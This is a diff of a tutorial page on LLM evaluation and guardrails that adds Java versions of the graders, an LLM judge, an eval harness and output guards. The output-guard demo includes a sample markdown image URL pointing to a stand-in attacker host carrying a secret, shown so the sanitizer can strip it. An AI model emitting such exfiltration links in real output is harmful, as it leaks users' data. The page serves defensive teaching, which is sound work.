@@ -127,7 +127,9 @@
   </table></div>
   <div class="callout tip"><span class="callout-title">Prefer the cheapest grader that works</span><p>Use code checks wherever possible (format, required fields, citations present, forbidden phrases absent). Use an LLM judge for what code can't check. Use humans to <em>calibrate</em> the judge and to review a sample regularly, not to grade every run.</p></div>
 
-  <pre data-lang="python" data-title="code_graders.py — cheap, deterministic checks"><code>import json, re
+  <div class="tabs" data-sync="lang">
+    <div class="tab-panel" data-tab="Python">
+    <pre data-lang="python" data-title="code_graders.py — cheap, deterministic checks"><code>import json, re
 
 def grade_json_schema(output: str, required: set[str]) -> bool:
     try:
@@ -147,6 +149,55 @@ def grade_no_invented_urls(output: str, allowed_hosts: set[str]) -> bool:
 def grade_tool_call(trace: list[dict], name: str, args: dict) -> bool:
     return any(c["name"] == name and all(c["input"].get(k) == v for k, v in args.items())
                for c in trace)                              # the agent called the right tool correctly</code></pre>
+    </div>
+    <div class="tab-panel" data-tab="Java">
+    <pre data-lang="java" data-title="CodeGraders.java"><code>import com.fasterxml.jackson.databind.JsonNode;
+import com.fasterxml.jackson.databind.ObjectMapper;
+import java.util.List;
+import java.util.Map;
+import java.util.Set;
+import java.util.regex.Matcher;
+import java.util.regex.Pattern;
+
+/** Cheap, deterministic checks: run them on every case before reaching for an LLM judge. */
+public final class CodeGraders {
+    private static final ObjectMapper JSON = new ObjectMapper();
+    private static final Pattern HOST = Pattern.compile("https?://([^/\\s)]+)");
+
+    public static boolean jsonHasFields(String output, Set&lt;String&gt; required) {
+        try {
+            JsonNode data = JSON.readTree(output);
+            // all required keys present
+            return data.isObject() &amp;&amp; required.stream().allMatch(data::has);
+        } catch (Exception e) {
+            return false;
+        }
+    }
+
+    public static boolean mentions(String output, List&lt;String&gt; must, List&lt;String&gt; mustNot) {
+        String text = output.toLowerCase();
+        return must.stream().allMatch(m -&gt; text.contains(m.toLowerCase()))
+            &amp;&amp; mustNot.stream().noneMatch(m -&gt; text.contains(m.toLowerCase()));
+    }
+
+    public static boolean noInventedUrls(String output, Set&lt;String&gt; allowedHosts) {
+        Matcher m = HOST.matcher(output);
+        while (m.find()) {
+            if (!allowedHosts.contains(m.group(1))) return false;
+        }
+        return true;
+    }
+
+    public record ToolCall(String name, Map&lt;String, Object&gt; input) {}
+
+    /** The agent called the right tool with the right arguments. */
+    public static boolean calledTool(List&lt;ToolCall&gt; trace, String name, Map&lt;String, Object&gt; args) {
+        return trace.stream().anyMatch(c -&gt; c.name().equals(name)
+            &amp;&amp; args.entrySet().stream().allMatch(e -&gt; e.getValue().equals(c.input().get(e.getKey()))));
+    }
+}</code></pre>
+    </div>
+  </div>
 
   <h4>Writing graders that measure the right thing</h4>
   <ul>
@@ -204,7 +255,9 @@ def grade_tool_call(trace: list[dict], name: str, args: dict) -> bool:
     <div class="card"><h5><span class="ico">🔬</span>Validate against humans</h5><p>Have humans label 100–200 outputs, run the judge on the same items, and measure agreement (below). Re-check whenever you change the judge prompt or model.</p></div>
   </div>
   <div class="callout warn"><span class="callout-title">Known judge biases</span><p><strong>Position bias</strong> (prefers the first or second option), <strong>verbosity bias</strong> (prefers longer answers), <strong>self-preference</strong> (rates outputs from its own model family higher), and <strong>leniency</strong> (passes things a strict expert wouldn't). Mitigate with swapped orderings, length-neutral rubrics, a judge from a different model family where practical, and human calibration.</p></div>
-  <pre data-lang="python" data-title="judge.py — a faithfulness judge with structured output"><code>import anthropic
+  <div class="tabs" data-sync="lang">
+    <div class="tab-panel" data-tab="Python">
+    <pre data-lang="python" data-title="judge.py — a faithfulness judge with structured output"><code>import anthropic
 from pydantic import BaseModel, Field
 
 client = anthropic.Anthropic()
@@ -229,6 +282,46 @@ def judge(question: str, context: str, answer: str) -> Verdict:
         output_format=Verdict,
     )
     return response.parsed_output          # a validated Verdict object</code></pre>
+    </div>
+    <div class="tab-panel" data-tab="Java">
+    <pre data-lang="java" data-title="FaithfulnessJudge.java (record → JSON Schema)"><code>import com.anthropic.client.AnthropicClient;
+import com.anthropic.client.okhttp.AnthropicOkHttpClient;
+import com.anthropic.models.messages.MessageCreateParams;
+import com.fasterxml.jackson.annotation.JsonPropertyDescription;
+import java.util.List;
+
+public class FaithfulnessJudge {
+    public record Verdict(
+        @JsonPropertyDescription("One or two sentences, written before the verdict") String reasoning,
+        @JsonPropertyDescription("Claims in the answer not backed by the context") List&lt;String&gt; unsupportedClaims,
+        @JsonPropertyDescription("PASS or FAIL") String verdict) {}
+
+    private static final String RUBRIC = """
+        You are a strict evaluator of a support assistant.
+        PASS only if every factual claim in &lt;answer&gt; is supported by &lt;context&gt;
+        and the answer addresses &lt;question&gt;. Otherwise FAIL.
+        Ignore style and length. Do not use outside knowledge.""";
+
+    private final AnthropicClient client = AnthropicOkHttpClient.fromEnv();
+
+    public Verdict judge(String question, String context, String answer) {
+        var params = MessageCreateParams.builder()
+            .model("claude-opus-5-5")
+            .maxTokens(2000L)
+            .system(RUBRIC)
+            // the JSON Schema comes from the record
+            .outputConfig(Verdict.class)
+            .addUserMessage("&lt;question&gt;" + question + "&lt;/question&gt;\n&lt;context&gt;" + context
+                + "&lt;/context&gt;\n&lt;answer&gt;" + answer + "&lt;/answer&gt;")
+            .build();
+        return client.messages().create(params).content().stream()
+            .flatMap(b -&gt; b.text().stream())
+            .findFirst().orElseThrow()
+            .text();                                     // a typed Verdict
+    }
+}</code></pre>
+    </div>
+  </div>
 
   <p>To measure whether a judge can be trusted, compare its labels with human labels. Raw agreement is misleading when one label dominates (if 90% of outputs pass, a judge that always says PASS agrees 90% of the time). <strong>Cohen's kappa</strong> corrects for agreement expected by chance:</p>
   <div class="eq"><span class="eq-label">Cohen's kappa</span>
@@ -282,7 +375,9 @@ def judge(question: str, context: str, answer: str) -> Verdict:
   </ul>
 
   <h4>A complete minimal eval harness</h4>
-  <pre data-lang="python" data-title="run_eval.py"><code>import json, statistics
+  <div class="tabs" data-sync="lang">
+    <div class="tab-panel" data-tab="Python">
+    <pre data-lang="python" data-title="run_eval.py"><code>import json, statistics
 from collections import defaultdict
 
 def run_eval(cases_path: str, app, graders: dict) -> dict:
@@ -299,6 +394,89 @@ def run_eval(cases_path: str, app, graders: dict) -> dict:
     report["overall"] = round(statistics.mean(r["passed"] for r in rows), 3)
     json.dump(rows, open("results.json", "w"), indent=2)   # keep outputs for error analysis
     return report</code></pre>
+    </div>
+    <div class="tab-panel" data-tab="Java">
+    <pre data-lang="java" data-title="EvalRunner.java + GoldenSetTest.java"><code>import com.fasterxml.jackson.databind.ObjectMapper;
+import java.io.IOException;
+import java.nio.file.Files;
+import java.nio.file.Path;
+import java.util.ArrayList;
+import java.util.List;
+import java.util.Map;
+import java.util.TreeMap;
+import java.util.function.BiPredicate;
+import java.util.function.Function;
+
+public class EvalRunner {
+    public record Case(String id, String input, List&lt;String&gt; tags, String grader, List&lt;String&gt; must) {}
+    public record Row(String id, boolean passed, String output) {}
+    public record Report(double overall, Map&lt;String, Double&gt; byTag, List&lt;Row&gt; rows) {}
+
+    private static final ObjectMapper JSON = new ObjectMapper();
+
+    public static Report run(Path casesJsonl, Function&lt;String, String&gt; app,
+                             Map&lt;String, BiPredicate&lt;Case, String&gt;&gt; graders) throws IOException {
+        Map&lt;String, List&lt;Boolean&gt;&gt; byTag = new TreeMap&lt;&gt;();
+        List&lt;Row&gt; rows = new ArrayList&lt;&gt;();
+        for (String line : Files.readAllLines(casesJsonl)) {
+            if (line.isBlank()) continue;
+            Case c = JSON.readValue(line, Case.class);
+            // your system under test
+            String output = app.apply(c.input());
+            boolean passed = graders.get(c.grader()).test(c, output);
+            rows.add(new Row(c.id(), passed, output));
+            c.tags().forEach(t -&gt; byTag.computeIfAbsent(t, k -&gt; new ArrayList&lt;&gt;()).add(passed));
+        }
+        Map&lt;String, Double&gt; rates = new TreeMap&lt;&gt;();
+        byTag.forEach((tag, v) -&gt; rates.put(tag, rate(v)));
+        // keep outputs for error analysis
+        JSON.writerWithDefaultPrettyPrinter()
+            .writeValue(Path.of("results.json").toFile(), rows);
+        return new Report(rate(rows.stream().map(Row::passed).toList()), rates, rows);
+    }
+
+    private static double rate(List&lt;Boolean&gt; v) {
+        return v.stream().filter(b -&gt; b).count() / (double) v.size();
+    }
+}
+
+
+// ---- GoldenSetTest.java: the same run as a CI gate (JUnit 5) ----
+
+import static org.junit.jupiter.api.Assertions.assertTrue;
+
+import java.nio.file.Path;
+import java.util.List;
+import java.util.Map;
+import java.util.Set;
+import java.util.function.BiPredicate;
+import org.junit.jupiter.api.Tag;
+import org.junit.jupiter.api.Test;
+
+/** Runs in CI like any other test (tag it so it only runs in the eval stage: it costs money). */
+@Tag("eval")
+class GoldenSetTest {
+    // the system under test
+    private final SupportAssistant assistant = new SupportAssistant();
+
+    @Test
+    void goldenSetMeetsTheBar() throws Exception {
+        Map&lt;String, BiPredicate&lt;EvalRunner.Case, String&gt;&gt; graders = Map.of(
+            "mentions", (c, out) -&gt; CodeGraders.mentions(out, c.must(), List.of()),
+            "json", (c, out) -&gt; CodeGraders.jsonHasFields(out, Set.of("category", "priority")));
+
+        EvalRunner.Report report = EvalRunner.run(Path.of("evals/golden.jsonl"), assistant::answer, graders);
+
+        assertTrue(report.overall() &gt;= 0.90, "overall pass rate " + report.overall());
+        report.byTag().forEach((tag, rate) -&gt;
+            // no slice may regress quietly
+            assertTrue(rate &gt;= 0.80, "slice '" + tag + "' dropped to " + rate));
+    }
+
+    static class SupportAssistant { String answer(String q) { return ""; } }
+}</code></pre>
+    </div>
+  </div>
   <p>That's the whole idea: fixed cases, a system under test, graders, per-slice scores and saved outputs you can read. Platforms add history, dashboards and collaboration on top, but this loop is the core.</p>
 
   <div class="exercise"><span class="ex-title">Check your understanding · 12.1</span>
@@ -522,7 +700,9 @@ tests:
     <div class="answer">Threat modeling turns "is it secure?" into a list of concrete flows, each with an explicit control. Repeat it whenever you add a tool, a data source or a new way for content to leave the system.</div>
   </div></div>
 
-  <pre data-lang="python" data-title="output_guards.py — deterministic checks on model output"><code>import re
+  <div class="tabs" data-sync="lang">
+    <div class="tab-panel" data-tab="Python">
+    <pre data-lang="python" data-title="output_guards.py — deterministic checks on model output"><code>import re
 from urllib.parse import urlparse
 
 ALLOWED_HOSTS = {"help.fellowship-bank.example", "fellowship-bank.example"}
@@ -541,6 +721,52 @@ def check_send_email(args: dict, user_domain: str) -> None:
     for rcpt in args["to"]:
         if not rcpt.lower().endswith("@" + user_domain):
             raise PermissionError(f"external recipient {rcpt} requires explicit approval")</code></pre>
+    </div>
+    <div class="tab-panel" data-tab="Java">
+    <pre data-lang="java" data-title="OutputGuards.java"><code>import java.net.URI;
+import java.util.List;
+import java.util.Set;
+import java.util.regex.Pattern;
+
+public final class OutputGuards {
+    private static final Set&lt;String&gt; ALLOWED_HOSTS = Set.of("help.fellowship-bank.example", "fellowship-bank.example");
+    private static final Pattern MD_IMAGE = Pattern.compile("!\\[[^\\]]*\\]\\(([^)\\s]+)[^)]*\\)");
+    private static final Pattern URL = Pattern.compile("https?://[^\\s)\\]&gt;\"']+");
+
+    /** Remove images and links to unknown hosts before rendering model output. */
+    public static String sanitizeMarkdown(String text) {
+        // images can exfiltrate data via their URL
+        String noImages = MD_IMAGE.matcher(text).replaceAll(m -&gt;
+            allowed(m.group(1)) ? java.util.regex.Matcher.quoteReplacement(m.group()) : "");
+        return URL.matcher(noImages).replaceAll(m -&gt;
+            allowed(m.group()) ? java.util.regex.Matcher.quoteReplacement(m.group()) : "[link removed]");
+    }
+
+    private static boolean allowed(String url) {
+        try {
+            String host = URI.create(url).getHost();
+            return host != null &amp;&amp; ALLOWED_HOSTS.contains(host);
+        } catch (IllegalArgumentException e) {
+            return false;
+        }
+    }
+
+    /** Validate a tool call in code, regardless of what the prompt said. */
+    public static void checkSendEmail(List&lt;String&gt; to, String userDomain) {
+        for (String rcpt : to) {
+            if (!rcpt.toLowerCase().endsWith("@" + userDomain)) {
+                throw new SecurityException("external recipient " + rcpt + " requires explicit approval");
+            }
+        }
+    }
+
+    public static void main(String[] args) {
+        System.out.println(sanitizeMarkdown(
+            "See https://help.fellowship-bank.example/fees and ![x](https://evil.example/p?d=SECRET) or http://evil.example/a"));
+    }
+}</code></pre>
+    </div>
+  </div>
 
   <h4>Measuring guardrails</h4>
   <p>Every guardrail makes two kinds of mistake, so measure both on labeled test sets: an <strong>attack set</strong> (known injection and jailbreak attempts, including ones from your own red-teaming) and a <strong>benign set</strong> of realistic legitimate requests, especially ones that look superficially risky (a security engineer asking how SQL injection works).</p>
